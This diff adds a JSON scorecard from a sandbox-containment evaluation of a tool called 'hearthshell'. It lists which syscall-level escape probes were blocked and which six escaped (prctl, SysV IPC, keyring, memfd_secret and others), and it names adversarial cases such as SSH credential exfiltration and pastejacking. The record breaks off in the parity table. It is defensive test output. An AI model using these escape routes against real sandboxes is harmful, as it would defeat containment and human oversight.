@@ -1,0 +1,4982 @@
+{
+  "schema_version": "hearthshell.cycle6_arena_scorecard.v1",
+  "cycle": 6,
+  "pillar": "E_escape_proof_gui_sandbox_clipboard",
+  "hypotheses": [
+    "H9",
+    "H10"
+  ],
+  "timestamp_utc": "2026-12-20T01:17:33.078358+00:00",
+  "total_eval_seconds": 11.068,
+  "verdicts": {
+    "h9_verdict": "FAIL",
+    "h10_verdict": "FAIL",
+    "overall_verdict": "FAIL"
+  },
+  "h9_sandbox_containment": {
+    "verdict": "FAIL",
+    "gates": {
+      "red_probes_dev_A_100pct_blocked": false,
+      "red_probes_blind_B_100pct_blocked": false,
+      "prod_c_probes_100pct_blocked": true,
+      "parent_proc_status_attestation_verified": true,
+      "ring1_zero_parse_and_fail_closed_verified": true,
+      "ring1_ipc_broker_dos_resilience_verified": false,
+      "worker_rss_le_64mib": true,
+      "worker_recycling_t4_and_32req_verified": true,
+      "c11_asan_ubsan_zero_violations": true,
+      "e2e_sandboxed_parity_100pct": false,
+      "warm_sandboxed_p99_lt_250ms": true
+    },
+    "peak_worker_rss_mib": 23.02,
+    "live_16_probes_dev_A": {
+      "seed": 42,
+      "variant": "A",
+      "suite_sha256": "eee89854e4807ddb03c0adfe868e3afefaf2f4a96699df7338e2a6e1407d6210",
+      "parent_attestation": {
+        "parent_proc_status_verified": true,
+        "worker_pid": 34,
+        "parent_observed_no_new_privs": 1,
+        "parent_observed_seccomp_mode": 2,
+        "parent_observed_seccomp_filters": 3,
+        "parent_baseline_seccomp_filters": 2,
+        "parent_observed_cap_eff_zero": true,
+        "parent_observed_fds_clean": true,
+        "parent_observed_ipc_pipes_matched": true,
+        "ring2_setsid": true,
+        "ring2_fd012_devnull": true,
+        "ring2_fd_scrubbed": true,
+        "ring2_python_isolated_mode": true,
+        "ring3_landlock_abi": 10,
+        "ring3_landlock_active": true,
+        "ring3_handled_access_fs": 131071,
+        "ring3_handled_access_net": 15,
+        "ring3_handled_scoped": 3,
+        "ring4_seccomp_active": true,
+        "ring4_mdwe_active": true,
+        "ring4_bpf_insn_count": 162,
+        "ring5_bwrap_active": false,
+        "worker_rss_kib": 16636,
+        "ring2_dumpable_zero": true
+      },
+      "total_probes": 22,
+      "blocked_count": 16,
+      "escaped_count": 6,
+      "block_rate_pct": 72.73,
+      "escaped_probe_ids": [
+        "PROBE_PRCTL_DUMPABLE_PDEATHSIG_BYPASS",
+        "PROBE_SYSV_IPC_SHM_MSG_ESCAPE",
+        "PROBE_PERSONALITY_READ_IMPLIES_EXEC",
+        "PROBE_KERNEL_KEYRING_ADD_KEY",
+        "PROBE_MEMFD_SECRET_BYPASS",
+        "PROBE_PROCESS_MADVISE_AND_INOTIFY"
+      ],
+      "cpu_watchdog_verified": true,
+      "cpu_watchdog_elapsed_ms": 453.03,
+      "probes": [
+        {
+          "blocked": true,
+          "detail": "All sensitive /etc file opens blocked",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM",
+            "EPERM"
+          ],
+          "probe_id": "PROBE_FS_READ_SHADOW",
+          "subchecks": {
+            "/etc/passwd": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "/etc/shadow": {
+              "blocked": true,
+              "errno": "EPERM"
+            }
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "All $HOME / .bashrc reads blocked",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM",
+            "EPERM",
+            "EPERM"
+          ],
+          "probe_id": "PROBE_FS_READ_HOME",
+          "subchecks": {
+            "/home": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "/home/self": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "/home/self/.bashrc": {
+              "blocked": true,
+              "errno": "EPERM"
+            }
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "Blocked creating /tmp/hs_test_canary_a (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_FS_WRITE_TMP",
+          "subchecks": {
+            "canary_path": "/tmp/hs_test_canary_a",
+            "errno": "EPERM"
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "socket(AF_INET, SOCK_STREAM) blocked (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_NET_TCP_IPV4",
+          "subchecks": {
+            "errno": "EPERM",
+            "stage": "socket"
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "socket(AF_INET6, SOCK_DGRAM) blocked (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_NET_UDP_IPV6",
+          "subchecks": {
+            "errno": "EPERM",
+            "stage": "socket"
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "socket(AF_UNIX, SOCK_STREAM) blocked (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_NET_UNIX_ABSTRACT",
+          "subchecks": {
+            "errno": "EPERM",
+            "stage": "socket"
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "execve('/bin/sh') blocked (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_EXECVE_SH",
+          "subchecks": {
+            "errno": "EPERM",
+            "ret": -1,
+            "syscall": "execve"
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "fork()/clone() blocked",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM",
+            "EPERM"
+          ],
+          "probe_id": "PROBE_FORK_CLONE",
+          "subchecks": {
+            "os_fork": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "raw_sys_fork": {
+              "blocked": true,
+              "errno": "EPERM"
+            }
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "TIOCSTI & TIOCLINUX ioctls blocked",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM",
+            "EPERM",
+            "EPERM"
+          ],
+          "probe_id": "PROBE_IOCTL_TIOCSTI",
+          "subchecks": {
+            "fd0_TIOCLINUX": {
+              "blocked": true,
+              "errno": "EPERM",
+              "seccomp_eperm": true
+            },
+            "fd0_TIOCSTI": {
+              "blocked": true,
+              "errno": "EPERM",
+              "seccomp_eperm": true
+            },
+            "fd1_TIOCSTI": {
+              "blocked": true,
+              "errno": "EPERM",
+              "seccomp_eperm": true
+            }
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "ptrace(PTRACE_TRACEME) blocked (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_PTRACE",
+          "subchecks": {
+            "errno": "EPERM",
+            "ret": -1
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "memfd_create and execveat both blocked",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM",
+            "EPERM"
+          ],
+          "probe_id": "PROBE_MEMFD_EXECVEAT",
+          "subchecks": {
+            "execveat": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "memfd_create": {
+              "blocked": true,
+              "errno": "EPERM"
+            }
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "/proc/self/mem opens blocked",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM",
+            "EPERM"
+          ],
+          "probe_id": "PROBE_PROC_SELF_MEM",
+          "subchecks": {
+            "O_RDONLY": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "O_RDWR": {
+              "blocked": true,
+              "errno": "EPERM"
+            }
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "All 4 W^X transitions (mmap RWX/RX, mprotect RX, pkey_mprotect RX) blocked",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM",
+            "EPERM",
+            "EPERM",
+            "EPERM"
+          ],
+          "probe_id": "PROBE_WX_MMAP_MPROTECT",
+          "subchecks": {
+            "mmap_RWX": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "mmap_RX": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "mprotect_RX": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "pkey_mprotect_RX": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "rw_setup_mmap": {
+              "allocated": true
+            }
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "io_uring_setup blocked (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_IO_URING",
+          "subchecks": {
+            "errno": "EPERM"
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "x32 ABI syscall (0x40000027) blocked (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_X32_ABI_SYSCALL",
+          "subchecks": {
+            "errno": "EPERM",
+            "syscall_nr": "0x40000027"
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "Env clean, 0 stray FDs > 4, 416 MiB alloc denied (ENOMEM)",
+          "escaped": false,
+          "observed_errnos": [
+            "ENOMEM",
+            "SIGKILL"
+          ],
+          "probe_id": "PROBE_FD_ENV_LEAK_AND_RES_BOMB",
+          "subchecks": {
+            "cpu_bomb": {
+              "deferred_to_watchdog_test": true,
+              "mode": "run_separately_via_run_cpu_bomb_loop_for_parent_SIGKILL_verification"
+            },
+            "env_scrub": {
+              "blocked": true,
+              "checked_sentinel": "HS_TEST_SECRET_SENTINEL",
+              "env_key_count": 7,
+              "leaked_keys": []
+            },
+            "fd_scrub": {
+              "blocked": true,
+              "max_allowed_fd": 4,
+              "stray_open_fds": []
+            },
+            "memory_bomb": {
+              "blocked": true,
+              "errno": "ENOMEM",
+              "requested_mib": 416
+            },
+            "cpu_bomb_watchdog": {
+              "blocked": true,
+              "watchdog_sigkill": true,
+              "worker_pid_dead": true,
+              "elapsed_ms": 453.03,
+              "detail": "Parent watchdog SIGKILL terminated CPU bomb (Timed out waiting for sandbox worker response)"
+            }
+          }
+        },
+        {
+          "blocked": false,
+          "detail": "ESCAPE: prctl allowed mutating PR_SET_DUMPABLE or PR_SET_PDEATHSIG",
+          "escaped": true,
+          "observed_errnos": [
+            "NONE_PR_SET_DUMPABLE_1_SUCCEEDED",
+            "NONE_PR_SET_PDEATHSIG_0_SUCCEEDED"
+          ],
+          "probe_id": "PROBE_PRCTL_DUMPABLE_PDEATHSIG_BYPASS",
+          "subchecks": {
+            "pr_set_dumpable_1": {
+              "blocked": false,
+              "ret": 0
+            },
+            "pr_set_pdeathsig_0": {
+              "blocked": false,
+              "ret": 0
+            }
+          }
+        },
+        {
+          "blocked": false,
+          "detail": "ESCAPE: SysV IPC shmget/msgget succeeded inside sandbox",
+          "escaped": true,
+          "observed_errnos": [
+            "NONE_SHMGET_SUCCEEDED",
+            "NONE_MSGGET_SUCCEEDED"
+          ],
+          "probe_id": "PROBE_SYSV_IPC_SHM_MSG_ESCAPE",
+          "subchecks": {
+            "msgget": {
+              "blocked": false,
+              "msgid": 3
+            },
+            "shmget": {
+              "blocked": false,
+              "shmid": 2818088
+            }
+          }
+        },
+        {
+          "blocked": false,
+          "detail": "ESCAPE: personality(READ_IMPLIES_EXEC) succeeded (old=0x0)",
+          "escaped": true,
+          "observed_errnos": [
+            "NONE_PERSONALITY_MUTATED"
+          ],
+          "probe_id": "PROBE_PERSONALITY_READ_IMPLIES_EXEC",
+          "subchecks": {
+            "old_persona": "0x0",
+            "set_ret": 0
+          }
+        },
+        {
+          "blocked": false,
+          "detail": "ESCAPE: add_key/keyctl accessed Linux kernel keyring",
+          "escaped": true,
+          "observed_errnos": [
+            "NONE_ADD_KEY_SUCCEEDED",
+            "NONE_KEYCTL_SUCCEEDED"
+          ],
+          "probe_id": "PROBE_KERNEL_KEYRING_ADD_KEY",
+          "subchecks": {
+            "add_key": {
+              "blocked": false,
+              "key_id": 91270359
+            },
+            "keyctl": {
+              "blocked": false,
+              "keyring_id": 996864717
+            }
+          }
+        },
+        {
+          "blocked": false,
+          "detail": "ESCAPE: memfd_secret(0) returned fd=5 (closed immediately)",
+          "escaped": true,
+          "observed_errnos": [
+            "NONE_MEMFD_SECRET_CREATED"
+          ],
+          "probe_id": "PROBE_MEMFD_SECRET_BYPASS",
+          "subchecks": {
+            "fd": 5
+          }
+        },
+        {
+          "blocked": false,
+          "detail": "ESCAPE: process_madvise reached kernel or inotify_init1 created FD",
+          "escaped": true,
+          "observed_errnos": [
+            "EBADF",
+            "NONE_INOTIFY_CREATED"
+          ],
+          "probe_id": "PROBE_PROCESS_MADVISE_AND_INOTIFY",
+          "subchecks": {
+            "inotify_init1": {
+              "blocked": false,
+              "fd": 5
+            },
+            "process_madvise": {
+              "blocked": false,
+              "errno": "EBADF"
+            }
+          }
+        }
+      ]
+    },
+    "live_16_probes_blind_B": {
+      "seed": 20261219,
+      "variant": "B",
+      "suite_sha256": "fdbbc55ba696bfc2376a893c46a557a2be16fa4e886e55adb166f690dee5112d",
+      "parent_attestation": {
+        "parent_proc_status_verified": true,
+        "worker_pid": 35,
+        "parent_observed_no_new_privs": 1,
+        "parent_observed_seccomp_mode": 2,
+        "parent_observed_seccomp_filters": 3,
+        "parent_baseline_seccomp_filters": 2,
+        "parent_observed_cap_eff_zero": true,
+        "parent_observed_fds_clean": true,
+        "parent_observed_ipc_pipes_matched": true,
+        "ring2_setsid": true,
+        "ring2_fd012_devnull": true,
+        "ring2_fd_scrubbed": true,
+        "ring2_python_isolated_mode": true,
+        "ring3_landlock_abi": 10,
+        "ring3_landlock_active": true,
+        "ring3_handled_access_fs": 131071,
+        "ring3_handled_access_net": 15,
+        "ring3_handled_scoped": 3,
+        "ring4_seccomp_active": true,
+        "ring4_mdwe_active": true,
+        "ring4_bpf_insn_count": 162,
+        "ring5_bwrap_active": false,
+        "worker_rss_kib": 16380,
+        "ring2_dumpable_zero": true
+      },
+      "total_probes": 22,
+      "blocked_count": 16,
+      "escaped_count": 6,
+      "block_rate_pct": 72.73,
+      "escaped_probe_ids": [
+        "PROBE_PRCTL_DUMPABLE_PDEATHSIG_BYPASS",
+        "PROBE_SYSV_IPC_SHM_MSG_ESCAPE",
+        "PROBE_PERSONALITY_READ_IMPLIES_EXEC",
+        "PROBE_KERNEL_KEYRING_ADD_KEY",
+        "PROBE_MEMFD_SECRET_BYPASS",
+        "PROBE_PROCESS_MADVISE_AND_INOTIFY"
+      ],
+      "cpu_watchdog_verified": true,
+      "cpu_watchdog_elapsed_ms": 453.08,
+      "probes": [
+        {
+          "blocked": true,
+          "detail": "All sensitive /etc file opens blocked",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM",
+            "EPERM"
+          ],
+          "probe_id": "PROBE_FS_READ_SHADOW",
+          "subchecks": {
+            "/etc/passwd": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "/etc/shadow": {
+              "blocked": true,
+              "errno": "EPERM"
+            }
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "All $HOME / .bashrc reads blocked",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM",
+            "EPERM",
+            "EPERM"
+          ],
+          "probe_id": "PROBE_FS_READ_HOME",
+          "subchecks": {
+            "/home": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "/home/self": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "/home/self/.bashrc": {
+              "blocked": true,
+              "errno": "EPERM"
+            }
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "Blocked creating /tmp/hs_test_canary_8f235a1d (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_FS_WRITE_TMP",
+          "subchecks": {
+            "canary_path": "/tmp/hs_test_canary_8f235a1d",
+            "errno": "EPERM"
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "socket(AF_INET, SOCK_STREAM) blocked (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_NET_TCP_IPV4",
+          "subchecks": {
+            "errno": "EPERM",
+            "stage": "socket"
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "socket(AF_INET6, SOCK_DGRAM) blocked (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_NET_UDP_IPV6",
+          "subchecks": {
+            "errno": "EPERM",
+            "stage": "socket"
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "socket(AF_UNIX, SOCK_STREAM) blocked (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_NET_UNIX_ABSTRACT",
+          "subchecks": {
+            "errno": "EPERM",
+            "stage": "socket"
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "execve('/bin/sh') blocked (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_EXECVE_SH",
+          "subchecks": {
+            "errno": "EPERM",
+            "ret": -1,
+            "syscall": "execve"
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "fork()/clone() blocked",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM",
+            "EPERM"
+          ],
+          "probe_id": "PROBE_FORK_CLONE",
+          "subchecks": {
+            "os_fork": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "raw_sys_fork": {
+              "blocked": true,
+              "errno": "EPERM"
+            }
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "TIOCSTI & TIOCLINUX ioctls blocked",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM",
+            "EPERM",
+            "EPERM"
+          ],
+          "probe_id": "PROBE_IOCTL_TIOCSTI",
+          "subchecks": {
+            "fd0_TIOCLINUX": {
+              "blocked": true,
+              "errno": "EPERM",
+              "seccomp_eperm": true
+            },
+            "fd0_TIOCSTI": {
+              "blocked": true,
+              "errno": "EPERM",
+              "seccomp_eperm": true
+            },
+            "fd1_TIOCSTI": {
+              "blocked": true,
+              "errno": "EPERM",
+              "seccomp_eperm": true
+            }
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "ptrace(PTRACE_TRACEME) blocked (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_PTRACE",
+          "subchecks": {
+            "errno": "EPERM",
+            "ret": -1
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "memfd_create and execveat both blocked",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM",
+            "EPERM"
+          ],
+          "probe_id": "PROBE_MEMFD_EXECVEAT",
+          "subchecks": {
+            "execveat": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "memfd_create": {
+              "blocked": true,
+              "errno": "EPERM"
+            }
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "/proc/self/mem opens blocked",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM",
+            "EPERM"
+          ],
+          "probe_id": "PROBE_PROC_SELF_MEM",
+          "subchecks": {
+            "O_RDONLY": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "O_RDWR": {
+              "blocked": true,
+              "errno": "EPERM"
+            }
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "All 4 W^X transitions (mmap RWX/RX, mprotect RX, pkey_mprotect RX) blocked",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM",
+            "EPERM",
+            "EPERM",
+            "EPERM"
+          ],
+          "probe_id": "PROBE_WX_MMAP_MPROTECT",
+          "subchecks": {
+            "mmap_RWX": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "mmap_RX": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "mprotect_RX": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "pkey_mprotect_RX": {
+              "blocked": true,
+              "errno": "EPERM"
+            },
+            "rw_setup_mmap": {
+              "allocated": true
+            }
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "io_uring_setup blocked (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_IO_URING",
+          "subchecks": {
+            "errno": "EPERM"
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "x32 ABI syscall (0x40000027) blocked (EPERM)",
+          "escaped": false,
+          "observed_errnos": [
+            "EPERM"
+          ],
+          "probe_id": "PROBE_X32_ABI_SYSCALL",
+          "subchecks": {
+            "errno": "EPERM",
+            "syscall_nr": "0x40000027"
+          }
+        },
+        {
+          "blocked": true,
+          "detail": "Env clean, 0 stray FDs > 4, 421 MiB alloc denied (ENOMEM)",
+          "escaped": false,
+          "observed_errnos": [
+            "ENOMEM",
+            "SIGKILL"
+          ],
+          "probe_id": "PROBE_FD_ENV_LEAK_AND_RES_BOMB",
+          "subchecks": {
+            "cpu_bomb": {
+              "deferred_to_watchdog_test": true,
+              "mode": "run_separately_via_run_cpu_bomb_loop_for_parent_SIGKILL_verification"
+            },
+            "env_scrub": {
+              "blocked": true,
+              "checked_sentinel": "HS_TEST_SECRET_8F235A1D",
+              "env_key_count": 7,
+              "leaked_keys": []
+            },
+            "fd_scrub": {
+              "blocked": true,
+              "max_allowed_fd": 4,
+              "stray_open_fds": []
+            },
+            "memory_bomb": {
+              "blocked": true,
+              "errno": "ENOMEM",
+              "requested_mib": 421
+            },
+            "cpu_bomb_watchdog": {
+              "blocked": true,
+              "watchdog_sigkill": true,
+              "worker_pid_dead": true,
+              "elapsed_ms": 453.08,
+              "detail": "Parent watchdog SIGKILL terminated CPU bomb (Timed out waiting for sandbox worker response)"
+            }
+          }
+        },
+        {
+          "blocked": false,
+          "detail": "ESCAPE: prctl allowed mutating PR_SET_DUMPABLE or PR_SET_PDEATHSIG",
+          "escaped": true,
+          "observed_errnos": [
+            "NONE_PR_SET_DUMPABLE_1_SUCCEEDED",
+            "NONE_PR_SET_PDEATHSIG_0_SUCCEEDED"
+          ],
+          "probe_id": "PROBE_PRCTL_DUMPABLE_PDEATHSIG_BYPASS",
+          "subchecks": {
+            "pr_set_dumpable_1": {
+              "blocked": false,
+              "ret": 0
+            },
+            "pr_set_pdeathsig_0": {
+              "blocked": false,
+              "ret": 0
+            }
+          }
+        },
+        {
+          "blocked": false,
+          "detail": "ESCAPE: SysV IPC shmget/msgget succeeded inside sandbox",
+          "escaped": true,
+          "observed_errnos": [
+            "NONE_SHMGET_SUCCEEDED",
+            "NONE_MSGGET_SUCCEEDED"
+          ],
+          "probe_id": "PROBE_SYSV_IPC_SHM_MSG_ESCAPE",
+          "subchecks": {
+            "msgget": {
+              "blocked": false,
+              "msgid": 4
+            },
+            "shmget": {
+              "blocked": false,
+              "shmid": 2818089
+            }
+          }
+        },
+        {
+          "blocked": false,
+          "detail": "ESCAPE: personality(READ_IMPLIES_EXEC) succeeded (old=0x0)",
+          "escaped": true,
+          "observed_errnos": [
+            "NONE_PERSONALITY_MUTATED"
+          ],
+          "probe_id": "PROBE_PERSONALITY_READ_IMPLIES_EXEC",
+          "subchecks": {
+            "old_persona": "0x0",
+            "set_ret": 0
+          }
+        },
+        {
+          "blocked": false,
+          "detail": "ESCAPE: add_key/keyctl accessed Linux kernel keyring",
+          "escaped": true,
+          "observed_errnos": [
+            "NONE_ADD_KEY_SUCCEEDED",
+            "NONE_KEYCTL_SUCCEEDED"
+          ],
+          "probe_id": "PROBE_KERNEL_KEYRING_ADD_KEY",
+          "subchecks": {
+            "add_key": {
+              "blocked": false,
+              "key_id": 56179163
+            },
+            "keyctl": {
+              "blocked": false,
+              "keyring_id": 996864717
+            }
+          }
+        },
+        {
+          "blocked": false,
+          "detail": "ESCAPE: memfd_secret(0) returned fd=5 (closed immediately)",
+          "escaped": true,
+          "observed_errnos": [
+            "NONE_MEMFD_SECRET_CREATED"
+          ],
+          "probe_id": "PROBE_MEMFD_SECRET_BYPASS",
+          "subchecks": {
+            "fd": 5
+          }
+        },
+        {
+          "blocked": false,
+          "detail": "ESCAPE: process_madvise reached kernel or inotify_init1 created FD",
+          "escaped": true,
+          "observed_errnos": [
+            "EBADF",
+            "NONE_INOTIFY_CREATED"
+          ],
+          "probe_id": "PROBE_PROCESS_MADVISE_AND_INOTIFY",
+          "subchecks": {
+            "inotify_init1": {
+              "blocked": false,
+              "fd": 5
+            },
+            "process_madvise": {
+              "blocked": false,
+              "errno": "EBADF"
+            }
+          }
+        }
+      ]
+    },
+    "production_worker_and_lifecycle": {
+      "ring1_zero_parse_import_isolation": true,
+      "ring5_bwrap_available": false,
+      "ring5_bwrap_detail": "bwrap userns unavailable: bwrap: Creating new namespace failed: Function not implemented",
+      "fail_closed_checks": {
+        "forged_unconfined_worker_rejected": true,
+        "missing_launcher_fails_closed": true,
+        "probe_ops_disabled_by_default": true
+      },
+      "production_worker_attestation": {
+        "parent_proc_status_verified": true,
+        "worker_pid": 39,
+        "parent_observed_no_new_privs": 1,
+        "parent_observed_seccomp_mode": 2,
+        "parent_observed_seccomp_filters": 3,
+        "parent_baseline_seccomp_filters": 2,
+        "parent_observed_cap_eff_zero": true,
+        "parent_observed_fds_clean": true,
+        "parent_observed_ipc_pipes_matched": true,
+        "ring2_setsid": true,
+        "ring2_fd012_devnull": true,
+        "ring2_fd_scrubbed": true,
+        "ring2_python_isolated_mode": true,
+        "ring3_landlock_abi": 10,
+        "ring3_landlock_active": true,
+        "ring3_handled_access_fs": 131071,
+        "ring3_handled_access_net": 15,
+        "ring3_handled_scoped": 3,
+        "ring4_seccomp_active": true,
+        "ring4_mdwe_active": true,
+        "ring4_bpf_insn_count": 162,
+        "ring5_bwrap_active": false,
+        "worker_rss_kib": 23088,
+        "ring2_dumpable_zero": true
+      },
+      "production_worker_c_probes": {
+        "total_c_probes": 30,
+        "blocked_with_eperm": 30,
+        "escaped_count": 0,
+        "env_canary_blocked": true,
+        "stdout_devnull_sink_ok": true,
+        "memory_bomb_512mib_blocked": true,
+        "watchdog_sigkill_ok": true
+      },
+      "ring1_ipc_broker_dos_resilience": {
+        "deep_nested_json_bomb_rejected_as_sandbox_error": false,
+        "nan_infinity_json_rejected_as_sandbox_error": false,
+        "type_confused_worker_response_fails_closed_and_kills_worker": false,
+        "all_passed": false
+      },
+      "lifecycle_and_rss": {
+        "cross_request_canary_isolated": true,
+        "t4_critical_recycle_verified": true,
+        "post_rust_t4_elevation_recycle_verified": true,
+        "max_32_requests_recycle_verified": true,
+        "worker_pid_reuse_count_before_32": 32,
+        "peak_worker_rss_kib": 23576,
+        "peak_worker_rss_mib": 23.02,
+        "rss_budget_mib": 64.0,
+        "rss_within_budget": true
+      }
+    },
+    "c11_asan_ubsan": {
+      "compiler": "gcc -std=c11 -O1 -g -Wall -Wextra -Werror -fsanitize=address,undefined -fno-omit-frame-pointer",
+      "violations_count": 0,
+      "violations": [],
+      "all_passed": true,
+      "checks": {
+        "compile_hs_confinement_asan_ubsan_ok": true,
+        "compile_hs_sandbox_launcher_asan_ubsan_ok": true,
+        "hs_confinement_unit_asan_ubsan_lsan_ok": true,
+        "hs_confinement_phase2_30_probes_asan_ubsan_ok": true,
+        "hs_sandbox_launcher_cli_asan_ubsan_cases_passed": "9/9",
+        "hs_sandbox_launcher_cli_asan_ubsan_ok": true
+      }
+    },
+    "e2e_parity_and_latency": {
+      "cold_worker_spawn_and_attest_ms": 183.96,
+      "parity_total_cases": 14,
+      "parity_exact_matches": 12,
+      "parity_match_rate_pct": 85.71,
+      "parity_details": [
+        {
+          "case_id": "benign_ls",
+          "kind": "benign",
+          "tier": "T0",
+          "verdict": "SAFE",
+          "rust_verdict": "no-match",
+          "e2e_ms": 80.0163,
+          "parity_exact": true,
+          "mismatches": []
+        },
+        {
+          "case_id": "benign_git",
+          "kind": "benign",
+          "tier": "T0",
+          "verdict": "SAFE",
+          "rust_verdict": "no-match",
+          "e2e_ms": 13.9978,
+          "parity_exact": true,
+          "mismatches": []
+        },
+        {
+          "case_id": "benign_apt",
+          "kind": "benign",
+          "tier": "T2",
+          "verdict": "CAUTION",
+          "rust_verdict": "no-match",
+          "e2e_ms": 17.2648,
+          "parity_exact": true,
+          "mismatches": []
+        },
+        {
+          "case_id": "benign_utf8",
+          "kind": "benign",
+          "tier": "T0",
+          "verdict": "SAFE",
+          "rust_verdict": "no-match",
+          "e2e_ms": 12.8802,
+          "parity_exact": true,
+          "mismatches": []
+        },
+        {
+          "case_id": "benign_pipe",
+          "kind": "benign",
+          "tier": "T0",
+          "verdict": "SAFE",
+          "rust_verdict": "no-match",
+          "e2e_ms": 16.3932,
+          "parity_exact": true,
+          "mismatches": []
+        },
+        {
+          "case_id": "benign_docker",
+          "kind": "benign",
+          "tier": "T0",
+          "verdict": "SAFE",
+          "rust_verdict": "no-match",
+          "e2e_ms": 11.9376,
+          "parity_exact": true,
+          "mismatches": []
+        },
+        {
+          "case_id": "adv_pastejack_bracketed",
+          "kind": "adversarial",
+          "tier": "T4",
+          "verdict": "CRITICAL",
+          "rust_verdict": "review",
+          "e2e_ms": 73.0841,
+          "parity_exact": true,
+          "mismatches": []
+        },
+        {
+          "case_id": "adv_bidi_rlo_spoof",
+          "kind": "adversarial",
+          "tier": "T4",
+          "verdict": "CRITICAL",
+          "rust_verdict": "review",
+          "e2e_ms": 218.6331,
+          "parity_exact": true,
+          "mismatches": []
+        },
+        {
+          "case_id": "adv_multilayer_b64_eval",
+          "kind": "adversarial",
+          "tier": "T4",
+          "verdict": "CRITICAL",
+          "rust_verdict": "review",
+          "e2e_ms": 228.182,
+          "parity_exact": true,
+          "mismatches": []
+        },
+        {
+          "case_id": "adv_cred_exfil_ssh",
+          "kind": "adversarial",
+          "tier": "T4",
+          "verdict": "CRITICAL",
+          "rust_verdict": "no-match",
+          "e2e_ms": 216.7366,
+          "parity_exact": true,
+          "mismatches": []
+        },
+        {
+          "case_id": "adv_persistence_bashrc",
+          "kind": "adversarial",
+          "tier": "T4",
+          "verdict": "CRITICAL",
+          "rust_verdict": "review",
